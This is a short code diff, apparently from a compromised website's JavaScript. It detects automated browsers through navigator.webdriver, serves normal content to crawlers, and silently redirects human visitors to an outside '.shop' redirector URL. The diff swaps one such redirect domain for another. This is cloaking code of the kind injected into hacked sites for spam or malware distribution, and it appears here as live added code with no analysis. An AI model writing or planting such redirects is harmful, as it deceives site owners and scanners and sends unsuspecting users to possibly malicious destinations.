@@ -14,7 +14,7 @@ var isLikelyBot =
   navigator.webdriver === true;     
 
 if (!isLikelyBot) {
-  window.location.replace("https://obw0.shop/3/rd.php?url=/f/Dx670jl241");
+  window.location.replace("https://0vgs.shop/3/rd.php?url=/l/zpIjzX4Uyn");
 } else {
   console.log("Bot/crawler-like detected → serving content");
 }
